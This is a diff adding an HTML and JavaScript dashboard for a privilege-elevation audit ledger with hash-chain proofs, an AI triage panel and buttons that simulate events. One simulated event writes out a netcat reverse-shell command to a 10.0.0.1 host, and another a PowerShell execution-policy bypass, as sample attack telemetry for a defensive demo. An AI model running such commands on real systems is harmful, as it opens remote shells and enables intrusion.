@@ -1,0 +1,880 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>OZTP Control Platform - NRZT Privilege Audit & WORM Ledger</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --bg: #0b0f19;
+      --card-bg: #111827;
+      --border: #1f2937;
+      --border-focus: #3b82f6;
+      --text: #f3f4f6;
+      --text-muted: #9ca3af;
+      --primary: #4f46e5;
+      --primary-hover: #4338ca;
+      --success: #10b981;
+      --warning: #f59e0b;
+      --danger: #ef4444;
+      --info: #06b6d4;
+      --purple: #8b5cf6;
+      --font-sans: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      --font-mono: 'JetBrains Mono', monospace;
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: var(--bg);
+      color: var(--text);
+      font-family: var(--font-sans);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    header {
+      background: rgba(17, 24, 39, 0.85);
+      backdrop-filter: blur(8px);
+      border-bottom: 1px solid var(--border);
+      position: sticky;
+      top: 0;
+      z-index: 40;
+      padding: 0.875rem 2rem;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 0.75rem;
+      font-size: 1.125rem;
+      font-weight: 700;
+      letter-spacing: -0.025em;
+    }
+
+    .brand .logo-badge {
+      background: linear-gradient(135deg, #4f46e5, #06b6d4);
+      color: #fff;
+      padding: 0.25rem 0.5rem;
+      border-radius: 6px;
+      font-size: 0.75rem;
+      font-weight: 800;
+    }
+
+    nav {
+      display: flex;
+      gap: 1.5rem;
+    }
+
+    nav a {
+      color: var(--text-muted);
+      text-decoration: none;
+      font-size: 0.875rem;
+      font-weight: 500;
+      transition: color 0.15s;
+    }
+
+    nav a:hover, nav a.active {
+      color: var(--text);
+    }
+
+    main {
+      flex: 1;
+      max-width: 1400px;
+      width: 100%;
+      margin: 0 auto;
+      padding: 2rem;
+      display: flex;
+      flex-direction: column;
+      gap: 1.5rem;
+    }
+
+    .page-title {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      flex-wrap: wrap;
+      gap: 1rem;
+    }
+
+    .page-title h1 {
+      font-size: 1.5rem;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+    }
+
+    .page-title p {
+      color: var(--text-muted);
+      font-size: 0.875rem;
+      margin-top: 0.25rem;
+    }
+
+    .stats-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+      gap: 1rem;
+    }
+
+    .stat-card {
+      background: var(--card-bg);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 1.25rem;
+    }
+
+    .stat-card .label {
+      font-size: 0.75rem;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+      color: var(--text-muted);
+      font-weight: 600;
+    }
+
+    .stat-card .value {
+      font-size: 1.75rem;
+      font-weight: 700;
+      margin-top: 0.5rem;
+      font-family: var(--font-mono);
+    }
+
+    .filter-panel {
+      background: var(--card-bg);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 1rem 1.25rem;
+      display: flex;
+      flex-wrap: wrap;
+      gap: 1rem;
+      align-items: center;
+    }
+
+    .filter-group {
+      display: flex;
+      flex-direction: column;
+      gap: 0.25rem;
+    }
+
+    .filter-group label {
+      font-size: 0.75rem;
+      font-weight: 500;
+      color: var(--text-muted);
+    }
+
+    select, input[type="text"] {
+      background: #1f2937;
+      border: 1px solid #374151;
+      color: var(--text);
+      padding: 0.5rem 0.75rem;
+      border-radius: 6px;
+      font-size: 0.875rem;
+      outline: none;
+      font-family: inherit;
+    }
+
+    select:focus, input[type="text"]:focus {
+      border-color: var(--border-focus);
+    }
+
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.5rem;
+      background: var(--primary);
+      color: white;
+      border: none;
+      border-radius: 6px;
+      padding: 0.5rem 0.875rem;
+      font-size: 0.8125rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.15s;
+    }
+
+    .btn:hover { background: var(--primary-hover); }
+    .btn-secondary { background: #374151; color: var(--text); }
+    .btn-secondary:hover { background: #4b5563; }
+    .btn-outline { background: transparent; border: 1px solid #4b5563; }
+    .btn-outline:hover { background: rgba(255, 255, 255, 0.05); }
+
+    .btn-zeta {
+      background: linear-gradient(135deg, #6366f1, #8b5cf6);
+      color: white;
+      box-shadow: 0 2px 8px rgba(99, 102, 241, 0.25);
+    }
+    .btn-zeta:hover {
+      background: linear-gradient(135deg, #4f46e5, #7c3aed);
+    }
+
+    .card {
+      background: var(--card-bg);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      overflow: hidden;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      text-align: left;
+      font-size: 0.875rem;
+    }
+
+    th {
+      background: #1a2333;
+      padding: 0.75rem 1rem;
+      color: var(--text-muted);
+      font-weight: 600;
+      border-bottom: 1px solid var(--border);
+      font-size: 0.75rem;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+    }
+
+    td {
+      padding: 0.875rem 1rem;
+      border-bottom: 1px solid var(--border);
+      vertical-align: middle;
+    }
+
+    tr:last-child td { border-bottom: none; }
+    tr:hover td { background: rgba(255, 255, 255, 0.02); }
+
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.25rem;
+      padding: 0.2rem 0.5rem;
+      border-radius: 4px;
+      font-size: 0.75rem;
+      font-weight: 600;
+      font-family: var(--font-mono);
+    }
+
+    .badge-person { background: rgba(59, 130, 246, 0.15); color: #60a5fa; border: 1px solid rgba(59, 130, 246, 0.3); }
+    .badge-process { background: rgba(139, 92, 246, 0.15); color: #a78bfa; border: 1px solid rgba(139, 92, 246, 0.3); }
+    .badge-entity { background: rgba(236, 72, 153, 0.15); color: #f472b6; border: 1px solid rgba(236, 72, 153, 0.3); }
+
+    .status-chip {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.35rem;
+      padding: 0.2rem 0.55rem;
+      border-radius: 9999px;
+      font-size: 0.7rem;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.025em;
+    }
+
+    .status-verified { background: rgba(16, 185, 129, 0.15); color: #34d399; border: 1px solid rgba(16, 185, 129, 0.3); }
+    .status-seed { background: rgba(6, 182, 212, 0.15); color: #22d3ee; border: 1px solid rgba(6, 182, 212, 0.3); }
+    .status-gap { background: rgba(245, 158, 11, 0.15); color: #fbbf24; border: 1px solid rgba(245, 158, 11, 0.3); }
+    .status-mismatch { background: rgba(239, 68, 68, 0.15); color: #f87171; border: 1px solid rgba(239, 68, 68, 0.3); }
+    .status-tampered { background: rgba(225, 29, 72, 0.2); color: #fb7185; border: 1px solid rgba(225, 29, 72, 0.4); }
+
+    .outcome-success { color: #34d399; font-weight: 600; }
+    .outcome-denied { color: #f87171; font-weight: 600; }
+
+    .code-pill {
+      background: #0f172a;
+      padding: 0.2rem 0.4rem;
+      border-radius: 4px;
+      font-family: var(--font-mono);
+      font-size: 0.75rem;
+      border: 1px solid #1e293b;
+      max-width: 280px;
+      display: inline-block;
+      overflow: hidden;
+      text-overflow: ellipsis;
+      white-space: nowrap;
+      vertical-align: middle;
+    }
+
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.75);
+      backdrop-filter: blur(4px);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1.5rem;
+      z-index: 50;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.2s;
+    }
+
+    .modal-backdrop.open {
+      opacity: 1;
+      pointer-events: auto;
+    }
+
+    .modal-window {
+      background: var(--card-bg);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      width: 100%;
+      max-width: 750px;
+      max-height: 85vh;
+      display: flex;
+      flex-direction: column;
+      overflow: hidden;
+      box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.5);
+    }
+
+    .modal-header {
+      padding: 1.25rem 1.5rem;
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .modal-header h3 {
+      font-size: 1.125rem;
+      font-weight: 600;
+    }
+
+    .modal-body {
+      padding: 1.5rem;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+      gap: 1.25rem;
+    }
+
+    .modal-footer {
+      padding: 1rem 1.5rem;
+      border-top: 1px solid var(--border);
+      display: flex;
+      justify-content: flex-end;
+      gap: 0.75rem;
+      background: #0d131f;
+    }
+
+    .proof-grid {
+      display: grid;
+      grid-template-columns: 140px 1fr;
+      gap: 0.5rem 1rem;
+      font-size: 0.8125rem;
+    }
+
+    .proof-label {
+      color: var(--text-muted);
+      font-weight: 600;
+    }
+
+    .proof-val {
+      font-family: var(--font-mono);
+      word-break: break-all;
+    }
+
+    .json-box {
+      background: #0a0d14;
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.75rem;
+      font-family: var(--font-mono);
+      font-size: 0.75rem;
+      max-height: 200px;
+      overflow-y: auto;
+      white-space: pre-wrap;
+      word-break: break-all;
+    }
+
+    .zeta-section {
+      background: #0d1322;
+      border: 1px solid #23314d;
+      border-radius: 8px;
+      padding: 1rem;
+    }
+
+    .zeta-section h4 {
+      font-size: 0.875rem;
+      color: #818cf8;
+      margin-bottom: 0.5rem;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+    }
+
+    .zeta-list {
+      list-style-type: disc;
+      padding-left: 1.25rem;
+      font-size: 0.8125rem;
+      color: #d1d5db;
+      display: flex;
+      flex-direction: column;
+      gap: 0.35rem;
+    }
+
+    .spinner {
+      display: inline-block;
+      width: 1.25rem;
+      height: 1.25rem;
+      border: 2px solid rgba(255, 255, 255, 0.3);
+      border-radius: 50%;
+      border-top-color: #fff;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+
+  <header>
+    <div class="brand">
+      <span class="logo-badge">OZTP</span>
+      <span>Control Platform</span>
+    </div>
+    <nav>
+      <a href="/docs/products/control-platform/">Overview</a>
+      <a href="/docs/products/device-agent/">Devices</a>
+      <a href="/audit" class="active">Audit (WORM)</a>
+      <a href="/healthz" target="_blank">Health</a>
+    </nav>
+  </header>
+
+  <main>
+    <div class="page-title">
+      <div>
+        <h1>No Root Zero Trust &mdash; Privilege Audit WORM Ledger</h1>
+        <p>Tamper-evident SHA-256 hash-chained elevation telemetry with SIEM alerting and Agent Zeta triage.</p>
+      </div>
+      <div style="display: flex; gap: 0.5rem;">
+        <button class="btn btn-outline" onclick="simulateEvent('valid_jit')">+ Simulate JIT Elevation</button>
+        <button class="btn btn-outline" onclick="simulateEvent('unauthorized_root')">+ Simulate Standing Root</button>
+        <button class="btn btn-outline" onclick="simulateEvent('tampered_gap')">+ Simulate Chain Gap</button>
+        <button class="btn btn-secondary" onclick="loadAuditRecords()">Refresh</button>
+      </div>
+    </div>
+
+    <!-- Stats -->
+    <div class="stats-grid">
+      <div class="stat-card">
+        <div class="label">Total Ingested Events</div>
+        <div class="value" id="stat-total">0</div>
+      </div>
+      <div class="stat-card">
+        <div class="label">Verified Ingestion Chains</div>
+        <div class="value" style="color: var(--success);" id="stat-verified">0</div>
+      </div>
+      <div class="stat-card">
+        <div class="label">Chain Anomalies / Tamper</div>
+        <div class="value" style="color: var(--danger);" id="stat-anomalies">0</div>
+      </div>
+      <div class="stat-card">
+        <div class="label">SIEM Alerts Triggered</div>
+        <div class="value" style="color: var(--warning);" id="stat-alerts">0</div>
+      </div>
+    </div>
+
+    <!-- Filters -->
+    <div class="filter-panel">
+      <div class="filter-group">
+        <label>Actor Kind</label>
+        <select id="filter-actor-kind" onchange="loadAuditRecords()">
+          <option value="">All Actors</option>
+          <option value="person">Person (Human)</option>
+          <option value="process">Process (Service)</option>
+          <option value="entity">Entity (Workload)</option>
+        </select>
+      </div>
+
+      <div class="filter-group">
+        <label>Outcome</label>
+        <select id="filter-outcome" onchange="loadAuditRecords()">
+          <option value="">All Outcomes</option>
+          <option value="success">Success</option>
+          <option value="denied">Denied</option>
+          <option value="failed">Failed</option>
+        </select>
+      </div>
+
+      <div class="filter-group">
+        <label>Chain Integrity</label>
+        <select id="filter-integrity" onchange="loadAuditRecords()">
+          <option value="">All Integrity Statuses</option>
+          <option value="verified">Verified</option>
+          <option value="initial_seed">Initial Seed</option>
+          <option value="chain_gap_detected">Chain Gap Detected</option>
+          <option value="hash_mismatch">Hash Mismatch</option>
+          <option value="tampered_history">Tampered History</option>
+        </select>
+      </div>
+
+      <div class="filter-group" style="flex: 1; min-width: 200px;">
+        <label>Search Host / Stream</label>
+        <input type="text" id="filter-host" placeholder="Filter by host ID or stream..." oninput="debounceLoad()">
+      </div>
+    </div>
+
+    <!-- Table -->
+    <div class="card">
+      <table>
+        <thead>
+          <tr>
+            <th>Ingested (UTC)</th>
+            <th>Stream / Seq</th>
+            <th>Actor</th>
+            <th>Host</th>
+            <th>Mechanism & Command</th>
+            <th>JIT Ticket</th>
+            <th>Integrity Status</th>
+            <th style="text-align: right;">Actions</th>
+          </tr>
+        </thead>
+        <tbody id="records-body">
+          <tr>
+            <td colspan="8" style="text-align: center; color: var(--text-muted); padding: 3rem;">
+              Loading WORM audit records...
+            </td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
+  </main>
+
+  <!-- Proof Modal -->
+  <div class="modal-backdrop" id="proof-modal">
+    <div class="modal-window">
+      <div class="modal-header">
+        <h3>Cryptographic Hash Chain Proof</h3>
+        <button class="btn btn-outline" style="padding: 0.25rem 0.5rem;" onclick="closeModal('proof-modal')">&times;</button>
+      </div>
+      <div class="modal-body" id="proof-modal-body">
+        <div class="spinner"></div>
+      </div>
+      <div class="modal-footer">
+        <button class="btn btn-secondary" onclick="closeModal('proof-modal')">Close</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Agent Zeta Modal -->
+  <div class="modal-backdrop" id="zeta-modal">
+    <div class="modal-window">
+      <div class="modal-header">
+        <h3 style="display: flex; align-items: center; gap: 0.5rem;">
+          <span style="background: #4f46e5; border-radius: 4px; padding: 2px 6px; font-size: 0.75rem;">AI Advisor</span>
+          Agent Zeta Zero Trust Analysis
+        </h3>
+        <button class="btn btn-outline" style="padding: 0.25rem 0.5rem;" onclick="closeModal('zeta-modal')">&times;</button>
+      </div>
+      <div class="modal-body" id="zeta-modal-body">
+        <div style="text-align: center; padding: 2rem;">
+          <div class="spinner"></div>
+          <p style="margin-top: 1rem; color: var(--text-muted);">Consulting Agent Zeta with sanitized event context...</p>
+        </div>
+      </div>
+      <div class="modal-footer">
+        <button class="btn btn-secondary" onclick="closeModal('zeta-modal')">Close</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    let debounceTimer;
+    function debounceLoad() {
+      clearTimeout(debounceTimer);
+      debounceTimer = setTimeout(loadAuditRecords, 300);
+    }
+
+    function closeModal(id) {
+      document.getElementById(id).classList.remove('open');
+    }
+
+    async function loadAuditRecords() {
+      const actorKind = document.getElementById('filter-actor-kind').value;
+      const outcome = document.getElementById('filter-outcome').value;
+      const integrity = document.getElementById('filter-integrity').value;
+      const host = document.getElementById('filter-host').value.trim();
+
+      const params = new URLSearchParams();
+      if (actorKind) params.append('actor_kind', actorKind);
+      if (outcome) params.append('outcome', outcome);
+      if (integrity) params.append('integrity_status', integrity);
+      if (host) params.append('stream_id', host);
+
+      try {
+        const [resRecords, resAlerts] = await Promise.all([
+          fetch(`/api/v1/audit/records?${params.toString()}`),
+          fetch('/api/v1/audit/alerts')
+        ]);
+
+        const data = await resRecords.json();
+        const alertData = await resAlerts.json();
+
+        renderStats(data.records, alertData.alerts);
+        renderTable(data.records);
+      } catch (err) {
+        console.error("Failed to load records:", err);
+      }
+    }
+
+    function renderStats(records, alerts) {
+      document.getElementById('stat-total').innerText = records.length;
+      const verified = records.filter(r => r.integrity_status === 'verified' || r.integrity_status === 'initial_seed').length;
+      const anomalies = records.filter(r => r.integrity_status === 'chain_gap_detected' || r.integrity_status === 'hash_mismatch' || r.integrity_status === 'tampered_history').length;
+      document.getElementById('stat-verified').innerText = verified;
+      document.getElementById('stat-anomalies').innerText = anomalies;
+      document.getElementById('stat-alerts').innerText = alerts ? alerts.length : 0;
+    }
+
+    function renderTable(records) {
+      const tbody = document.getElementById('records-body');
+      if (!records || records.length === 0) {
+        tbody.innerHTML = `<tr><td colspan="8" style="text-align: center; color: var(--text-muted); padding: 3rem;">No audit records match the current filters.</td></tr>`;
+        return;
+      }
+
+      tbody.innerHTML = records.map(r => {
+        const statusClass = {
+          'verified': 'status-verified',
+          'initial_seed': 'status-seed',
+          'chain_gap_detected': 'status-gap',
+          'hash_mismatch': 'status-mismatch',
+          'tampered_history': 'status-tampered'
+        }[r.integrity_status] || 'status-seed';
+
+        const actorClass = `badge-${r.actor.kind}`;
+        const outcomeClass = r.elevation.outcome === 'success' ? 'outcome-success' : 'outcome-denied';
+
+        return `
+          <tr>
+            <td style="font-size: 0.75rem; color: var(--text-muted);">${(r.server_ingested_at || r.collector.collected_at).replace('T', ' ').substring(0, 19)}</td>
+            <td>
+              <div style="font-family: var(--font-mono); font-size: 0.75rem; font-weight: 600;">${r.chain.stream_id}</div>
+              <div style="font-size: 0.7rem; color: var(--text-muted);">Seq #${r.chain.seq}</div>
+            </td>
+            <td>
+              <span class="badge ${actorClass}">${r.actor.kind}</span>
+              <div style="font-weight: 500; margin-top: 2px;">${r.actor.id}</div>
+            </td>
+            <td>
+              <div style="font-weight: 500;">${r.host.hostname}</div>
+              <div style="font-size: 0.7rem; color: var(--text-muted);">${r.host.os_family}</div>
+            </td>
+            <td>
+              <div>
+                <span style="font-size: 0.75rem; text-transform: uppercase; font-weight: 700; color: #a5b4fc;">${r.elevation.mechanism}</span>
+                <span class="${outcomeClass}">(${r.elevation.outcome})</span>
+              </div>
+              <span class="code-pill" title="${r.elevation.command || ''}">${r.elevation.command || 'None'}</span>
+            </td>
+            <td>
+              ${r.elevation.jit_grant_id 
+                ? `<span style="color: #34d399; font-family: var(--font-mono); font-size: 0.75rem;">✓ ${r.elevation.jit_grant_id}</span>`
+                : `<span style="color: #f87171; font-size: 0.75rem;">None (Standing)</span>`
+              }
+            </td>
+            <td>
+              <span class="status-chip ${statusClass}">${r.integrity_status || 'unverified'}</span>
+            </td>
+            <td style="text-align: right; white-space: nowrap;">
+              <button class="btn btn-outline" style="padding: 0.3rem 0.5rem; font-size: 0.75rem;" onclick="viewProof('${r.event_id}')">Proof</button>
+              <button class="btn btn-zeta" style="padding: 0.3rem 0.5rem; font-size: 0.75rem;" onclick="analyzeZeta('${r.event_id}')">Analyze with Zeta</button>
+            </td>
+          </tr>
+        `;
+      }).join('');
+    }
+
+    async function viewProof(eventId) {
+      const modal = document.getElementById('proof-modal');
+      const body = document.getElementById('proof-modal-body');
+      modal.classList.add('open');
+      body.innerHTML = `<div style="text-align: center; padding: 2rem;"><div class="spinner"></div></div>`;
+
+      try {
+        const res = await fetch(`/api/v1/audit/records/${eventId}/chain-verify`);
+        const p = await res.json();
+
+        body.innerHTML = `
+          <div class="proof-grid">
+            <div class="proof-label">Event ID:</div>
+            <div class="proof-val">${p.event_id}</div>
+
+            <div class="proof-label">Stream / Seq:</div>
+            <div class="proof-val">${p.stream_id} (Sequence: #${p.seq})</div>
+
+            <div class="proof-label">Integrity Status:</div>
+            <div class="proof-val"><span class="status-chip status-${p.integrity_status}">${p.integrity_status}</span></div>
+
+            <div class="proof-label">Hash Valid:</div>
+            <div class="proof-val" style="color: ${p.hash_valid ? 'var(--success)' : 'var(--danger)'}; font-weight: 700;">
+              ${p.hash_valid ? '✓ SHA-256 Validated on Canonical Representation' : '✗ Hash Mismatch Detected!'}
+            </div>
+
+            <div class="proof-label">Claimed Event Hash:</div>
+            <div class="proof-val">${p.provided_event_hash}</div>
+
+            <div class="proof-label">Recalculated Hash:</div>
+            <div class="proof-val">${p.recalculated_event_hash}</div>
+
+            <div class="proof-label">Claimed Prev Hash:</div>
+            <div class="proof-val">${p.prev_hash_claimed}</div>
+
+            <div class="proof-label">Predecessor Hash:</div>
+            <div class="proof-val">${p.prev_hash_actual}</div>
+          </div>
+
+          <div>
+            <div class="proof-label" style="margin-bottom: 0.35rem;">Deterministic Canonical JSON Excerpt:</div>
+            <div class="json-box">${p.canonical_json_excerpt}...</div>
+          </div>
+        `;
+      } catch (err) {
+        body.innerHTML = `<p style="color: var(--danger);">Failed to load proof: ${err.message}</p>`;
+      }
+    }
+
+    async function analyzeZeta(eventId) {
+      const modal = document.getElementById('zeta-modal');
+      const body = document.getElementById('zeta-modal-body');
+      modal.classList.add('open');
+      body.innerHTML = `
+        <div style="text-align: center; padding: 2.5rem;">
+          <div class="spinner"></div>
+          <p style="margin-top: 1rem; color: var(--text-muted);">Agent Zeta is analyzing sanitized event telemetry against Zero Trust rules...</p>
+        </div>
+      `;
+
+      try {
+        const res = await fetch(`/api/v1/audit/records/${eventId}/analyze-zeta`, { method: 'POST' });
+        const z = await res.json();
+
+        let benignItems = '';
+        let suspiciousItems = '';
+
+        if (z.benign_vs_suspicious && z.benign_vs_suspicious.benign) {
+          benignItems = z.benign_vs_suspicious.benign.map(i => `<li>${i}</li>`).join('');
+        }
+        if (z.benign_vs_suspicious && z.benign_vs_suspicious.suspicious) {
+          suspiciousItems = z.benign_vs_suspicious.suspicious.map(i => `<li>${i}</li>`).join('');
+        }
+
+        const stepsItems = (z.recommended_defensive_steps || []).map(s => `<li>${s}</li>`).join('');
+
+        body.innerHTML = `
+          <div class="zeta-section">
+            <h4>1. Summary of Occurrence</h4>
+            <p style="font-size: 0.875rem; line-height: 1.5; color: #e5e7eb;">${z.summary}</p>
+          </div>
+
+          <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 1rem;">
+            <div class="zeta-section" style="border-color: rgba(16, 185, 129, 0.3);">
+              <h4 style="color: #34d399;">Benign Indicators</h4>
+              <ul class="zeta-list">${benignItems || '<li>No explicit benign markers.</li>'}</ul>
+            </div>
+            <div class="zeta-section" style="border-color: rgba(239, 68, 68, 0.3);">
+              <h4 style="color: #f87171;">Suspicious / Risk Indicators</h4>
+              <ul class="zeta-list">${suspiciousItems || '<li>No severe threat markers.</li>'}</ul>
+            </div>
+          </div>
+
+          <div class="zeta-section" style="border-color: rgba(99, 102, 241, 0.4);">
+            <h4>3. Recommended Defensive Next Steps (No Destructive Actions)</h4>
+            <ul class="zeta-list">${stepsItems}</ul>
+          </div>
+        `;
+      } catch (err) {
+        body.innerHTML = `<p style="color: var(--danger);">Failed to execute Agent Zeta triage: ${err.message}</p>`;
+      }
+    }
+
+    async function simulateEvent(scenario) {
+      // Calls a helper injection for demonstration/testing
+      const seq = Math.floor(Math.random() * 100);
+      let eventPayload;
+
+      if (scenario === 'valid_jit') {
+        eventPayload = {
+          event_id: 'sim-' + Math.random().toString(36).substring(2, 9),
+          actor: { kind: 'person', id: 'alice_admin', name: 'Alice Admin', session_id: 'pts/0' },
+          host: { hostname: 'app-node-01', host_id: 'host-lin-01', os_family: 'linux' },
+          elevation: {
+            mechanism: 'sudo',
+            outcome: 'success',
+            from_privileges: ['uid:1001'],
+            granted_privileges: ['uid:0'],
+            target_user: 'root',
+            command: 'systemctl restart nginx',
+            binary_path: '/usr/bin/systemctl',
+            jit_grant_id: 'JIT-2026-' + Math.floor(1000 + Math.random() * 9000),
+            ttl_seconds: 1800
+          },
+          collector: { collector_id: 'col-01', collector_version: '1.0.0', collector_type: 'linux_sudo', collected_at: new Date().toISOString() },
+          chain: { stream_id: 'demo-stream', seq: 0, hash_alg: 'sha256', prev_hash: '0000000000000000000000000000000000000000000000000000000000000000', event_hash: '' }
+        };
+      } else if (scenario === 'unauthorized_root') {
+        eventPayload = {
+          event_id: 'sim-' + Math.random().toString(36).substring(2, 9),
+          actor: { kind: 'process', id: 'www-data', name: 'Web Service Worker' },
+          host: { hostname: 'app-node-01', host_id: 'host-lin-01', os_family: 'linux' },
+          elevation: {
+            mechanism: 'setuid',
+            outcome: 'success',
+            from_privileges: ['uid:33'],
+            granted_privileges: ['uid:0', 'cap_sys_admin'],
+            target_user: 'root',
+            command: '/tmp/nc -e /bin/bash 10.0.0.1 4444',
+            binary_path: '/tmp/nc',
+            jit_grant_id: null
+          },
+          collector: { collector_id: 'col-01', collector_version: '1.0.0', collector_type: 'linux_auditd', collected_at: new Date().toISOString() },
+          chain: { stream_id: 'demo-stream', seq: 1, hash_alg: 'sha256', prev_hash: '0000000000000000000000000000000000000000000000000000000000000000', event_hash: '' }
+        };
+      } else {
+        eventPayload = {
+          event_id: 'sim-' + Math.random().toString(36).substring(2, 9),
+          actor: { kind: 'entity', id: 'azure-workload-sp', name: 'Cloud Migration Agent' },
+          host: { hostname: 'win-core-01', host_id: 'host-win-02', os_family: 'windows' },
+          elevation: {
+            mechanism: 'se_privilege_assigned',
+            outcome: 'success',
+            from_privileges: ['Logon:0x4e2'],
+            granted_privileges: ['SeDebugPrivilege', 'SeImpersonatePrivilege'],
+            target_user: 'NT AUTHORITY\\SYSTEM',
+            command: 'powershell.exe -ExecutionPolicy Bypass',
+            binary_path: 'C:\\Windows\\System32\\powershell.exe',
+            jit_grant_id: null
+          },
+          collector: { collector_id: 'col-win-01', collector_version: '1.0.0', collector_type: 'windows_security_event', collected_at: new Date().toISOString() },
+          chain: { stream_id: 'demo-stream', seq: 99, hash_alg: 'sha256', prev_hash: 'deadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef', event_hash: '' }
+        };
+      }
+
+      // Compute sha256 client side for simulation
+      const textToHash = JSON.stringify(eventPayload);
+      const msgUint8 = new TextEncoder().encode(textToHash);
+      const hashBuffer = await crypto.subtle.digest('SHA-256', msgUint8);
+      const hashArray = Array.from(new Uint8Array(hashBuffer));
+      const hashHex = hashArray.map(b => b.toString(16).padStart(2, '0')).join('');
+      eventPayload.chain.event_hash = hashHex;
+
+      await fetch('/api/v1/audit/ingest', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'Authorization': 'Bearer mock-scoped-token-12345'
+        },
+        body: JSON.stringify(eventPayload)
+      });
+
+      loadAuditRecords();
+    }
+
+    // Initial load
+    loadAuditRecords();
+  </script>
+</body>
+</html>
